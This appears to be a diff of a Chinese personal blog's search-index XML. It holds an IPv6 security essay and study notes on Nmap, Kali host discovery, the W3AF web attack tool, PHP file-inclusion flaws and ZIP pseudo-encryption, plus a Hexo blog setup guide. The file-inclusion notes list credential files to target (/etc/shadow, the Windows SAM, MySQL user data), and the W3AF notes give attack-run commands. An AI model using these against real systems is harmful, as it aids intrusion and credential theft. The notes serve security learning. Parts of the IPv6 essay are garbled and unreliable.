+    <content><![CDATA[IPv6安全机制论述
+目  录
+1 IPv6安全隐患.. 1
+ 1.1 IPv6安全技术简介… 1
+ 1.1.1 IPv6安全技术的历史背景… 1
+  1.1.2 IPv6安全技术的特点… 1
+ 1.2 IPv6安全隐患… 2
+  1.2.1 IPv4向IPv6过渡技术的隐患… 2
+  1.2.2 IPv6中组播技术缺陷的隐患… 3
+  1.2.3 邻居发现协议的隐患… 3
+  1.2.4 邻居发现协议的隐患… 3
+2 方法措施.. 5
+ 2.1 应对IPv6安全隐患的措施… 5
+ 2.1.1 加大防护技术的研究投入… 5
+ 2.1.2 加快信息安全产品研制。… 5
+3 技术实现.. 6
+ 3.1 IPv6认证… 6
+  3.1.1 IPv6身份认证的实现… 6
+  3.1.2 层次移动IP接入认证设计… 6
+  3.2 IPv6加密技术过程… 8
+  3.2.1 IPv6加密分析… 8
+  3.2.2 IPv6验证与加密的结合分析… 8
+4 结论与展望.. 10
+1 IPv6安全隐患1.1 IPv6安全技术简介1.1.1 IPv6安全技术的历史背景
+以IPv4为核心技术的Internet获得巨大成功，但随着网络技术的飞速发展，IPv4地址资源的枯竭，以及其固有的局限性无法满足网络发展的需求，也带来了一些问题，比如现有的IPv4地址匮乏、服务保障问题等。自从2017年《推进互联网协议第六版（IPv6）规模部署行动计划》发布以来，经过数年的努力，我国电信网络基础设施IPv6改造已全面完成。目前IPv6正在政府部门的推动下大规模部署，中国也拥有了IPv6根服务器。截至2019年7月，全国已有12.78亿用户获得IPv6地址，主要互联网应用活跃用户数已达2.01亿户。政府网、政务网、中央媒体、中央企业网站和各大门户网站均已实现IPv6升级改造，已能支持IPv4和IPv6访问，各行业内网升级改造也正逐步展开。我国将长期处于IPv4和IPv6的混合环境之下，从而也带来了新的安全挑战，新形式下的风险防范亟待关注，如何做好新环境下的安全防护，也将是今后的重要课题。
+1.1.2 IPv6安全技术的特点
+（1）地址空间大
+这是 IPv6 最大的特点，IPv6 地址一共有 128 bit。作为对比，IPv4 仅有 32 bit；如果要直观体现 128 bit 究竟大了多少的话，IPv6 的地址数量等于 IPv4 地址数量再乘以三个 42 亿。这就是为什么有人敢说 IPv6 可以为每一粒沙都分配 IP 地址的原因。
+（2）精简报文结构
+IPv6 的报文结构相比 IPv4 精简了许多。IPv4 的报文长度不固定，且有一个变化无常的 option 字段来实现一些功能；IPv6 在此前提下长度固定，且将 option 字段、分片的字段的功能转移到 IPv6 扩展报头中。这就极大的精简了 IPv6 的报文结构，更多的功能通过添加不同的扩展报头来实现。
+（3）实现自动配置和前缀重新编址
+在 IPv6 网络环境中，路由器会通告自身接口的前缀信息给终端设备；终端设备通过 IPv6 前缀，然后自己通过计算生成接口标识就可以为自己生成一个可用的 IPv6 地址，同时还会将路由作为自己的默认网关。就算这时需要将已经获得 IPv6 地址的终端设备移动到另一个网段的网络接入，那终端设备也可以通过上述过程自动更改自己的 IPv6 地址。
+（4）支持层次化网络结构
+IPv6 不再像 IPv4 一样按照 A、B、C等分类来划分地址，而是通过IANA-&gt;RIR -&gt;ISP 这样的顺序来分配的。
+IANA 是国际互联网号码分配机构，RIR是区域互连网注册管理机构，ISP是一些运营商（例如电信、移动、联通）。IANA 会合理给五个 RIR（我们所在区域的机构是 APNIC 亚太网络信息中心） 来分配 IPv6 地址，然后五个 RIR 再向区域内的国家合理配置地址，每个国家分配到的地址再交给 ISP 运营商，然后运营商再来合理的分配资源给用户。
+在这个分配过程中将能够尽力避免出现网络地址子网不连续的情况，这样可以更好的聚合路由，减少骨干网络上的路由条目。
+（5）更好的支持 QoS
+IPv6 通过两个方面来更好的支持了 QoS：优先级字段有 6 bit 可以用作优先级表示，可以表示64个不同的优先级。新增的流标签字段可以配合源地址、目的地址来定义一条数据流。早期流分类要通过源IP、目的IP、源端口、目的端口、协议五元组才能定义一条数据流，而这个定义过程需要拆封装到传输层才可以定义。有了流标签字段以后，可以直接通过网络层的信息就可以实现流分类，这样就大大地提高了流分类的效率。
+（6）原生支持端到端的安全
+IPv6 的扩展报头中有一个认证报头、封装安全净载报头，这两个报头是 IPsec 定义的。通过这两个报头网络层自己就可以实现端到端的安全，而无需像 IPv4 协议一样需要其他协议的帮助。
+（7）支持移动特性
+IPv6 支持终端设备移动的特性，顾名思义就是在终端设备移动到另一个网络环境中也可以快速恢复通讯（这还是概念，在实验中。未正式投入使用）。比如一个主机从网络A环境中迁移到了网络B环境中，主机通过前缀重新编址得知自己的网络位置，于是乎向以前的网关路由器发送报文来通告自己的新地址。以前的网关路由器只要收到发给主机的数据就会截获并发送到主机的新地址；主机收到数据之后就会知道有人想与自己通信，就会给这个数据的源地址发送一个报文，通告自己现在的新地址。这样主机就算迁移了到了新的网络环境也可以实现流量不断的能力。
+1.2 IPv6安全隐患1.2.1 IPv4向IPv6过渡技术的隐患
+从协议本身来看，IPv6 与 IPv4 并没有太大的区别：它 是一个无连接的网络协议，使用与 IPv4 相同的下层服务， 并向上层提供相同的服务。双栈机制安全风险
+（1）过渡期间双栈部署的网络中同时运行着 IPv4、IPv6 两个逻辑通道，增加了设备&#x2F;系统的暴露面，也意味着防火墙、安全网关等防护设备需同时配置双栈策略，导致策略管理复杂度加倍，防护被穿透的机会加倍。IPv4 网络中，部分操作系统缺省启动了 IPv6 自动地址配置功能，使得 IPv4 网络中存在隐蔽的 IPv6 通道，由于该 IPv6 通道并没有进行防护配置，攻击者可以利用 IPv6 通道实施攻击。此外，双栈系统的复杂性也会增加网络节点的数据转发负担，导致网络节点的故障率增加。
+（2）隧道机制安全风险在隧道环境下，部分隧道机制仅要求隧道出入口节点对报文进行简单的封装和解封，缺乏内置认证、加密等安全功能，导致攻击者可能截取隧道报文，伪造用户地址并伪装成合法用户发起攻击。以 IPv6 Over IPv4 为例，攻击者可伪造内层、外层地址发起仿冒攻击等安全风险。此外，由于部分隧道机制未采取对隧道封装内容的检查，因此，攻击者可将 IPv4 流量承载在 IPv6 报文中，导致原来 IPv4 网络的攻击流量经由 IPv6 的“掩护”后穿越防护造成威胁。
+（3）翻译机制安全风险
+翻译机制（协议转换）是为 IPv6 网络节点与 IPv4 网络节点相互通信提供透明的路由。翻译设备作为 IPv6 与 IPv4互连节点，易成为安全瓶颈，面临地址池耗尽等常见 DDoS攻击威胁，攻击者可通过伪造大量 IPv6 地址向翻译节点发起地址转换请求，消耗地址池 IPv4 资源，同时导致合法用户无法获取 IPv4 地址，进而引发 IPv4 网络无法正常访问，导致网络瘫痪。
+双协议栈会带来新的安全问题，对于同时支持IPv4和IPv6的主机，黑客可以同时用两种协议进行协调攻击，发现两种协议中存在的安全弱点和漏洞，或者利用两种协议版本中安全设备的协调不足来逃避检测，而且双协议栈中一种协议的漏洞会影响另一种协议的正常工作。由于隧道机制对任何来源的数据包只进行简单的封装和解封，而不对IPv4和IPv6地址的关系做严格的检查，所以隧道机制的引入，会给网络安全带来更复杂的问题，也较多的出现安全隐患。
+1.2.2 IPv6中组播技术缺陷的隐患
+组播报文是通过UDP（用户数据报协议）进行传输的，所以它缺乏TCP（传输控制协议）所提供的可靠传输的功能。组播的开放性使通信数据缺乏机密性和完整性的安全保护，而IPv6组播所需的MLD等组播维护协议不能满足安全的需要。IP组播使用UDP，任何主机都可以向某个组播地址发送UDP包，并且低层组播机构将传送这些UDP包到所有组成员。由于在IPv6组播通信中，任何成员都可以利用MLD报文请求临近的路由加入组播群组，组播加入成员的约束机制很匮乏，无法保证通信的机密性，因此，对机密数据的窃听将非常容易。
+1.2.3 邻居发现协议的隐患
+在自动地址配置中，邻居发现协议（NDP）是基于IP的协议结构，用来完成邻居可达性检测、链路地址解析、路由及网络前缀发现、流量重定向等链路机制。报文身份的可鉴别性是NDP协议的主要安全需求，而哄骗报文攻击是其所而临的主要安全威胁。攻击者只要仿造节点不可达信息和重复地址检测，进行DoS攻击，或者传播虚假的路由响应和重定向报文，就能诱骗网络流量。
+1.2.4 邻居发现协议的隐患
+1.针对密码的攻击，对一些老版本的操作系统，有的组件不是在验证网络传输标识信息时进行信息保护，于是，窃听者可以捕获有效的用户名及其密码，掌握合法用户权限，进入机器内部破坏。
+2.针对密钥的攻击，IPv6下，IPSec的两种工作模式都要交换密钥，一旦攻击者破解到正确的密钥，就可以得到安全通信的访问权，监听发送者或接收者的传输数据，甚至解密或窜改数据。
+3.加密耗时过长引发的DoS攻击，加密需要很大的计算量，如果黑客向目标主机发送大规模看似合法事实上却是任意填充的加密数据包，目标主机将耗费大量CPU时间来检测数据包而无法回应其他用户的通信请求。
+2 方法措施2.1 应对IPv6安全隐患的措施2.1.1 加大防护技术的研究投入
+1.从IPv6协议的自身特点来看，容易受到分片攻击、邻居发现协议攻击、扩展头攻击等，应针对各种攻击类型的特点开展攻击原理分析、攻击检测、攻击防御、攻击解决方案研究。
+2.在IPv4向IPv6演进的过程中，应将过渡机制与安全问题结合起来，实现平滑、无缝、安全的过渡技术，进行新的安全体系设计。
+3.在新技术新应用结合方面，应开展IPv6环境下移动互联网、物联网、云计算等领域网络安全技术、管理及机制研究工作，如移动互联网下应关注IPv6的移动性安全管理，物联网中应关注IPv6在感知层应用的安全问题，云计算方面应关注基于IPv6的云计算平台安全解决方案等问题。
+2.1.2 加快信息安全产品研制。
+应对现有网络安全保障系统进行升级改造，提升对IPv6地址和网络环境的支持能力。根据《行动计划》的要求，各种安全产品应增强IPv6地址精准定位、侦查打击和快速处置能力，同时应开展针对IPv6的网络安全等级保护、个人信息保护、风险评估、通报预警、灾难备份及恢复等工作。
+3 技术实现3.1 IPv6认证3.1.1 IPv6身份认证的实现
+IPv6下身份认证的实现主要是通过其数据报的AH头。设计认证头部（AH）协议的目的是用来增加IP数据报的安全性。AH协议提供无连接的完整性、数据源认证和抗重放保护服务。数据完整性特征保证在传输过程中对数据报内容的修改都可以检测出来；认证特征使得终端系统或网络设备能够认证用户或应用的身份并相应地过滤通信量，它也可以防止在今天的Internet上可以观察到的地址欺骗攻击，AH还能对付重放攻击。然而，AH不提供任何保密：它不加密所保护的数据报。AH的作用是为IP数据流提供高强度的密码认证，以确保被修改过的数据报可以被检查出来。
+图1-2 AH报文头
+3.1.2 层次移动IP接入认证设计
+    层次移动IPv6引入移动锚点（MAP），作用如同一个本地家乡代理，它将代表其所服务的移动节点接收所有数据包，并将这些数据包封装后直接转发至移动节点的当前地址。如果移动节点在本地MAP域中更改其当前地址（即在线转交地址（LCOA）），只需在相应的MAP注册新的LCOA。因此，移动节点在对端节点或家乡代理注册本地转交地址（RCOA）后，如果移动节点在一个MAP域中移动，则LCOA不发生改变。这使移动节点的移动对于与其通信的对端节点是透明的。
+在无线链路情况下，层次移动IPv6可以减少通过空中接口发送到通信对端或家乡代理的消息数目。移动锚点的引入有利于移动IPv6协议减少与外部网络之间的移动信令传输。
+采用DHCPv6协议作为接入认证方式，在DHCPv6 Request消息中添加用户名和密码选项来传送认证信息。
+在层次移动IP的启动过程中，当MN收到路由通告，发现与自己的路由缓存中维护的路由前缀不一样时，发送一个信号量启动DHCPv6客户端子进程，开始接入认证过程。在DHCPv6协议中创建用户名、密码和认证失败选项，在填充选项内容时，用户名和密码通过对MN的配置文件进行读取操作，由AAA服务器预先分配给用户。
+在获取密码后通过标准的DES加密算法对原始密码采用双方协商好的密钥进行加密。由于DES只能对不大于8字节的字符进行加密，所以在加密过程中先计算原始密码的长度，如果小于或等于8字节则直接进行加密；如果大于8字节则截取前8个字节进行加密，再对剩余的字节进行相同的加密过程，把生成的密码拷贝到密码选项中。为了简化运算，在该文中默认密码字节不大于16字节，一般能满足实际运用。
+在客户端消息选项中，添加用户名和密码选项的标识，通过标识对相应的选项进行处理。当客户端在构建Request消息时，把定义好的用户名和密码标识通过系统函数添加到Request消息中，完成后发送该消息给服务器。
+DHCPv6服务器端收到Request消息后，通过switch语句对标识进行处理，获取选项中的用户名和密码密文字符，其中通过DES解密算法对收到的密文使用原先加密用的密钥进行解密。假如密文大于8个字节，则先对前8个字节进行解密，之后在对剩余的字节进行解密。把解密好的密码和用户名通过字符读取操作存到AAA的配置文件中。
+完成后在DHCPv6服务器创建子进程来启动AAA客户端程序，并且构造Reply报文，在其中创建一个消息队列来等待接收AAA客户端认证完成后返回的认证结果。如果收到认证成功标识，则从地址池中获取一个合法地址添加到该消息选项中完成后发送Reply消息。并且将MN的MAC地址和IP地址发送到包过滤器的访问控制列表（ACL）中；如果收到认证失败标识，则在构造的Reply消息中添加一个认证失败信息选项，该认证选项标识为OPTION_AUTH_FAIL。将认证失败信息添加到该选项中，并且删除准备分配给客户端的合法地址选项，完成后发送Reply消息。
+MN对收到的Reply报文进行判断，使用switch语句对消息中各选项进行处理。如果认证成功则含有地址选项标识，从中获取合法地址分配给接口使用，MN可以使用当地网络提供的服务或者完成切换绑定认证[5]过程。如果认证失败，不含有地址选项，而含有OPTION_AUTH_FAIL选项，MN可以获取该选项中相应的出错信息，进行再次认证或是退出该网络。
+3.2 IPv6加密技术过程3.2.1 IPv6加密分析
+    ESP，也就是IPv6当中的封装安全载荷，它的出现主要是为了实现IPv6与IPv6间混合业务的安全实现。其主要的工作流程是，ESP对所有的数据以及加载进行的舍监地严格的加密.提高其传输的机密性，从而达到避免无关用户对正在进行交换的信息进行监听的现象，只有可依赖的用户通过密钥方式才能够打开相关传输内容.另外，ESP在数据的完整性方面也有一定的贡献，DES(数据加密标准）是ESP的主要标准。
+3.2.2 IPv6验证与加密的结合分析
+使用AH与ESP是对一个IP数据包进行数据机密性、真实性与完整性提供的最初概念，所说在说，在设想范围之内，两个扩展报头会在许多不同的情况之间被同时使用，就会使得IP数据包的整体规格变大。这样一来，验证功能就会在ESP的报尾得到额外的嵌入，从而对ESP的序列号和有效载荷提供一种保护。所以说，在验证与加密的问题上，协议的研制者还存在关个待解决的问题，那就是同时使用AH与ESP和单单使用ESP报头的选择性问题，特别需要强调的是ESP的报伪可以为数据提供个验证功能。但是，无论是哪一种选择，在传输与隧道模式当中，进行数据传输之时，与AH与ESP的组合使用并无关系，esp头如图1-4所示。
+ 
+4.结论与展望为了满足广域网络的灵活组网、按需服务、差异化保障、网络可视化等需求，出现了以 SRv6（网络基础隧道）、VPN+&#x2F;Slicing（网络分片）、Detnet（确定性网络技术）、iFIT（随路流检测技术）、BIER6、APN6（应用感知网络）等协议为代表的IPv6+ 技术体系。这个技术体系实现网络统一部署、灵活编程、任意扩展，并支持网络可视、应用感知、弹性分片等能力，将成为下一代互联网部署的核心技术。
+IPv6 不是下一代互联网的全部，而是下一代互联网创新的起点和平台。随着 IPv6 的规模部署，以 SRv6 为代表的 IPv6+ 技术将在网络中广泛应用，形成像 MPLS 一样的一个时代，构建出自动化、可承诺的下一代网络，推动云业务的迅速发展的同时，助力企业数字化转型加速。
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>kali主机探测</title>
+    <url>/2021/09/13/25661/</url>
+    <content><![CDATA[ping：
+ping -c 5 s 2000 192.168.1.3 发送五个大小为2000字节的数据包（ICMP echo请求）
+arping -c 5 192.168.1.3 只能本地局域网内运行，无法跨路由器和网关，用于测试是否在线
+fping用于同时向多个主机发送ping请求，通过监视目标主机的回复来判断是否可用
+fping将尝试向每个目标发送三个ICMP echo包，如果目标不响应则判断为不可达
+nbtscan可用于通过扫描ip地址获取目标netbios名字信息的工具，生成包含主机ip，netbios计算机名，可用服务，登录用户名和mac地址的报告
+-hv查看运行服务
+系统识别：
+p0f：
+p0f -o &#x2F;root&#x2F;p0f.log 把登录信息保存在root&#x2F;p0f.log下
+xprobe2是一个主动的系统识别工具，通过模糊签名匹配，可能性猜测，签名数据库来识别操作系统，终端下输入xprobe2探测目标主机操作系统类型
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Nmap笔记</title>
+    <url>/2021/02/07/36723/</url>
+    <content><![CDATA[nmap是一款开源、免费的网络探测、安全审计的工具。
+nmap扫描原理：首先判断nmap输入的命令行中是否包含域名，如果包含需要利用DNS服务器进行域名解析，然后发送ICMP Echo Request来探测主机存活性，根据返回的数据表来得到机器信息
+使用指定dns服务器: –dns-servers 8.8.8.8 www.baidu.com
+对于已知主机存活或者防火墙的机器，可以使用-Pn参数停止之前的ICMP请求打到不触发防火墙安全机制
+端口状态:
+open表示端口处于开放状态
+closed 表示端口处于关闭状态;Filterd 表示端口处于过滤无法收到返回的probe状态;
+UnFilterd 表示端口收到返回的probe，但是无法确认;-
+opend&#x2F;UnFilterd 表示端口处于开放或者是过滤状态;
+closed&#x2F;UnFilterd 表示端口处于关闭或著未过滤状态。
+-h：查看自带的帮助信息
+nmap参数设置:nmap
+扫描单个目标机器
+扫端口：nmap 192.168.1.1
+tcp全扫描，与目标进行三次握手：nmap -sT 192.168.1.3
+使用syn扫描（半开连接） nmap -sS 192.168.1.3 nmap发送syn包后等待回应，如果接受sys&#x2F;ack包说明端口开放，如果收到rst包说明关闭，如果没有回应或者回应icmp不可达错误消息，说明端口被过滤
+扫描多个目标nmap 192.168.1.1 182.168.1.2 nmap 192.168.1.1-100
+扫描机器的系统和网络版本信息nmap -v -A 192.168.1.254
+如果扫描ipv6只需要加-6即可
+局域网内活跃信息（不进行主机发现）nmap -sn 192.168.1.1-254
+进行全面的扫描 nmap -T4 -A -v（T4表示时间级别配置4级）
+端口扫描nmap -sS （半开放扫描，不建立完整的tcp连接，使用tcp syn方式）
+-sT(较慢，建立完整tcp连接)
+-sA(检查防火墙的响应，确定防火墙是否屏蔽某个端口) -sU(判断udp端口的情况)
+-p扫描指定端口 -F快速模式，默认扫描top100的端口
+-sN -p 21,22,80,1433,3389 192.168.1.3 NULL扫描，不会设置任何控制位，-p指对特定端口进行扫描
+-sV 192.168.1.3探测服务版本
+-sN -p 21,22,80,1433,3306,3389 192.168.1.3 -oX dk.html参数-oX在当前目录下生成dk.html文件用于保存扫描信息
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>W3AF简单应用</title>
+    <url>/2021/08/15/38971/</url>
+    <content><![CDATA[WGF是一个we应用安全的攻击、审计平台，通过增加插件来对功能进行扩展。这是一款用python写的工具，可以查看所有源代码。支持GUL，也支持命令行模式。
+本框架拥有三种类型的插件：漏洞挖掘挖掘(discowe ry)、漏洞分析（aunit）和漏洞攻击(attack)。漏洞挖掘插件只负责一件事情：搜寻新的URL、表单和其它注入点(injection points)。Web spider便是一个经典的漏洞挖掘插件。这个插件以一个URL为输入，然后得到一个或多个注入点。当用户使用多个这种类型的插件时，这些插件会运行这样的循环：如果插件A在第一次运行时发现了一个新的URlL,w3af内核将这个urL传递给插件B。如果插件b发现了一个新的URL，它也将被发送给插件A。这个过程将一直持续下去，所有的插件都将运行工作，占用应用资源，直到无法运行漏洞挖掘应用。
+漏洞分析插件则获取那些漏洞挖掘插件找到的注入点，为了发现漏洞，混洞分析插件会向所有可注入点发送特别设计的数据。例如使用一个漏洞分析插件来获取SQL注入的漏洞。漏涓攻击插件的作用是利用分析插件发现的漏洞。它们通常会得到一个远程服务器的shell，或者一个利用SQL注入漏洞获取的远程数据库表。
+kali终端中输入w3af_console 启动控制台
+help显示可用命令参数，所有菜单均提供help view set back命令
+用view命令列出所有可配置参数，set用于改变一个值，back返回上一层菜单
+输入plugins启动插件
+输入“crawl find_backdoors phpinfo web_spider”，启用 find_backdoors 、phpinfo 和web_spider三个插件
+输入list audit 列出所有用于漏洞的插件
+输入命令”audit blind_sqli file_upload os_commanding sql xss”启用这五个插件
+输入”list output” 设置输出插件。
+输入”output config text_file”设置输出信息的存储文件
+输入”view”查看存储设置参数
+输入”set output_file &#x2F;home&#x2F;w3af.txt”设置输出文件，back返回上一级
+输入”target”、”set target [http://192.168.1.3:8080/2/index.php“ &#x2F;&#x2F;设置目标地址参数
+“star”开始攻击
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>文件包含漏洞</title>
+    <url>/2021/07/05/39427/</url>
+    <content><![CDATA[include_once()如果该文件中的代码已经被包含了，则不会再次包含
+include与require区别：
+如果有错误，include会继续执行后面的。require则会停止
+highlight_file() 函数对文件进行 PHP 语法高亮显示
+PHP里用点拼接
+PHP中addslashes函数是把单引号、双引号、反斜杠前添加反斜杠
+
+file：&#x2F;&#x2F;—访问本地文件系统
+http：&#x2F;&#x2F;—访问HTTP URL
+ftp：&#x2F;&#x2F;—访问FTP URL
+php：&#x2F;&#x2F;—访问各种I &#x2F; O流
+zlib：&#x2F;&#x2F;—压缩流
+data：&#x2F;&#x2F;—数据（RFC 2397）
+glob：&#x2F;&#x2F;—查找匹配模式的路径名
+phar：&#x2F;&#x2F;— PHP存档
+ssh2：&#x2F;&#x2F;—安全外壳2
+rar：&#x2F;&#x2F;— RAR
+ogg：&#x2F;&#x2F;—音频流
+Expect：&#x2F;&#x2F;—流程交互流
+
+能够打开并包含本地文件的漏洞，被称为本地文件包含漏洞
+远程文件包含漏洞。是指能够包含远程服务器上的文件并执行
+开启：php.ini中的
+allow_url_fopen &#x3D; On
+allow_url_include &#x3D; On
+00%截断：
+由于操作系统使用c语言写的，C语言默认0x00（&#x2F;0）是作为字符串的结尾，操作系统在识别的时候，读取到\0时达到字符串的结束，可以用burp抓包修改
+一些常见的敏感信息路径：
+Windows系统：
+c:\boot.ini &#x2F;&#x2F; 查看系统版本c:\windows\system32\inetsrv\MetaBase.xml &#x2F;&#x2F; IIS配置文件c:\windows\repair\sam &#x2F;&#x2F; 存储Windows系统初次安装的密码c:\ProgramFiles\mysql\my.ini &#x2F;&#x2F; MySQL配置c:\ProgramFiles\mysql\data\mysql\user.MYD &#x2F;&#x2F; MySQL root密码c:\windows\php.ini &#x2F;&#x2F; php 配置信息Linux&#x2F;Unix系统：
+&#x2F;etc&#x2F;passwd &#x2F;&#x2F; 账户信息&#x2F;etc&#x2F;shadow &#x2F;&#x2F; 账户密码文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache2默认配置文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;extra&#x2F;httpd-vhost.conf &#x2F;&#x2F; 虚拟网站配置&#x2F;usr&#x2F;local&#x2F;app&#x2F;php5&#x2F;lib&#x2F;php.ini &#x2F;&#x2F; PHP相关配置&#x2F;etc&#x2F;httpd&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache配置文件&#x2F;etc&#x2F;my.conf &#x2F;&#x2F; mysql 配置文件
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>zip伪加密</title>
+    <url>/2021/02/05/45361/</url>
+    <content><![CDATA[zip伪加密是在文件头的加密标志位做修改，进而再打开文件时识被别为加密压缩包一个 ZIP 文件由三个部分组成：压缩源文件数据区+压缩源文件目录区+压缩源文件目录结束标志压缩源文件数据区：50 4B 03 04：这是头文件标记（0x04034b50）  *14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密）（有加密就是09 00改为00 00 即可打开伪加密zip）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度00 00：扩展记录长度6B65792E7478740BCECC750E71ABCE48CDC9C95728CECC2DC849AD284DAD0500压缩源文件目录区：*50 4B 01 02：目录中文件文件头标记(0x02014b50)3F 00：压缩使用的 pkware 版本14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密，这个更改这里进行伪加密，改为09 00打开就会提示有密码了）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度24 00：扩展字段长度00 00：文件注释长度00 00：磁盘开始号00 00：内部文件属性20 00 00 00：外部文件属性00 00 00 00：局部头部偏移量6B65792E7478740A00200000000000010018006558F04A1CC5D001BDEBDD3B1CC5D001BDEBDD3B1CC5D001压缩源文件目录结束标志：50 4B 05 06：目录结束标记00 00：当前磁盘编号00 00：目录区开始磁盘编号01 00：本磁盘上纪录总数01 00：目录区中纪录总数59 00 00 00：目录区尺寸大小3E 00 00 00：目录区对第一张磁盘的偏移量00 00：ZIP 文件注释长度
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Hexo+Gitee搭建个人博客</title>
+    <url>/2021/01/05/47918/</url>
+    <content><![CDATA[环境搭建
+Git.
+
+Node.js
+
+最新的 Node.js 已经集成了 npm
+
+npm
+
+
+
+官网地址：
+
+Node.js
+https://git-scm.com/
+
+
+开始搭建1. 安装 Hexonodejs、git、notepad++和7z的安装过程省略。主要要说的是hexo的安装和配置。再以上几个安装好后，注意测试是否可以再命令行可以使用：git,npm这里虽然使用的是Windows值作但是全部都是使用命令完成，与Linux的命令相同，所以可以Linux也是可以完成的。Win+R-&gt; ‘cmd’ 打开命令行
+首先需要配置npm的国内源
+
+
+
+1  2
+npm config set registry https://registry.npm.taobao.org        #配置国内的镜像源  npm info hexo    # 测试查看hexo的安装信息，是否是taobao.org的源
+
+
+
+
+
+
+1  2
+npm install -g hexo   # 通过npm安装hexo  # -g 指定全局安装，可以使用hexo命令
+
+
+
+我这里再切换到桌面路径进行操作
+2. 初始化 Hexo
+
+
+1  2  3
+hexo init test        # 初始化创建，会创建test文件夹  cd test                # 进入test目录  npm install            # 进一步安装hexo所需文件
+
+
+
+初始化后，文件夹的目录如下：
+
+
+
+1  2  3  4  5  6  7  8  9  10  11
+.  ├── .deploy       #需要部署的文件  ├── node_modules  #Hexo插件  ├── public        #生成的静态网页文件  ├── scaffolds     #模板  ├── source        #博客正文和其他源文件等都应该放在这里  |   ├── _drafts   #草稿  |   └── _posts    #文章  ├── themes        #主题  ├── _config.yml   #全局配置文件  └── package.json
+
+
+
+3. 启动 Hexo
+
+
+1  2  3
+hexo clean   # 清除所有记录 &#x2F;hexo c  hexo generate  # 生成静态网页 &#x2F;hexo g  hexo server    # 启动服务 &#x2F;hexo s
+
+
+
+显示如下，则运行成功。
+INFO Hexo is running at http: &#x2F; &#x2F;1ocalhost ; 4000 . Press Ctr1+C to stop.
+然后使用浏览器访问 http://localhost:4000
+
+其实，如果你要求不高，我们再把它部署到码云（gitee）上，现在也可以说是完成了。
+4. 把博客部署到码云上
+首先说明一下，为什么选择码云，因为我也是通过 GitHub Page 实现的，不过最近 GitHub 经常性蹦，访问也比较慢，所以我就选择了码云实现一下，当然你有服务器就最好不过了。
+
+码云（gitee）：https://gitee.com/
+4.1 注册码云，创建仓库我们需要在 gitee 创建自己的账户（如果没有），然后再创建一个自己仓库
+
+输入仓库名称，其它默认即可，注意路径名要和自己用户名一样（后面解释）。
+
+4.2 生成&#x2F;添加 SSH 公钥码云 Gitee 、GitHub 提供了基于 SSH 协议的 Git 服务，在使用 SSH 协议访问仓库仓库之前，需要先配置好账户&#x2F;仓库的 SSH 公钥。
+配置 ssh 账户和邮箱
+邮箱不必与 GitHub、Gitee 账号相同，个人邮箱即可。
+
+
+
+1  2
+git config –global user.email *********@qq.com # 设置邮箱  git config –global user.name ‘****’   # 设置用户名
+
+
+
+查看账户和邮箱
+
+
+
+1  2
+git config –global user.name   git config –global user.email
+
+
+
+本地生成ssh公钥
+邮箱为刚配置好的账户邮箱
+
+
+
+1
+ssh-keygen -t rsa -C “&#x78;&#x78;&#120;&#120;&#120;&#64;&#120;&#120;&#x78;&#120;&#x78;&#46;&#99;&#x6f;&#109;“
+
+
+
+按照提示完成三次回车，即可生成 ssh key
+
+查看 ssh 公钥
+
+
+
+1  2  3
+在id_rsa.pub中  # 退出  :qa!
+
+
+
+复制公钥去 Gitee 粘贴，添加
+
+说明一下：
+
+GitHub、gitlab、码云三个平台可以使用一个公钥
+
+
+另外， GitHub 的测试代码如下:
+
+
+
+1  2  3  4
+ssh -T &#103;&#105;&#116;&#x40;&#x67;&#x69;&#x74;&#x68;&#x75;&#x62;&#46;&#99;&#x6f;&#109;      # 表示连接成功  Hi “您的用户名”! You’ve successfully authenticated, but GitHub does not provide shell access.
+
+
+
+4.3 配置连接 Gitee进入到我们新创建的仓库，复制项目地址
+
+复制 URL ，到 hexo 的配置文件 _config.yml，相应位置修改成如下：
+
+
+
+1  2  3  4
+deploy:    type: git                        # type为git    repo: &#103;&#x69;&#116;&#64;&#103;&#105;&#116;&#101;&#101;&#x2e;&#x63;&#111;&#x6d;:XXXXXX&#x2F;blog.git  # 仓库的 URL    branch: master
+
+
+
+
+注意：冒号后面一定要有空格，否则不能正确识别。
+
+4.4 部署博客安装自动部署发布工具，不然部署会报错
+
+
+
+1
+npm install hexo-deployer-git –save
+
+
+
+新建 deployer.sh 文件，输入代码：
+
+
+
+1  2  3
+hexo clean  hexo g   hexo d
+
+
+
+一键部署博客
+
+
+
+1
+sh deployer.sh
+
+
+
+5. Gitee Pages 设置在项目的服务中选择 Pages 选项
+
+默认配置，点击启动即可
+
+下图则成功开启，记住博客地址，之后可以点更新进行操作
+博客发布成功之后，可以访问博客地址，就可通过他提供的博客地址进行访问，预览在线博客啦！！
+如果博客的样式不对，则需要在_config.yml中配置下博客地址和路径：
+
+
+
+1  2
+url: “码云提供给您的博客地址”  root: &#x2F;
+
+
+
+再执行命令 sh deployer.sh 就可以啦，之后就是美化我们的博客了。
+6. 主题配置下载自己喜欢的主题，可以去 github 下载压缩包然后放到博客项目根目录下的 themes 中。
+然后配置 _config.yml
+
+
+
+1  2
+theme: “您的主题文件夹完整名称”    # 这里需要注意:后面要有一个空格，名称要和theme下的主题目录名称相同。
+
+
+
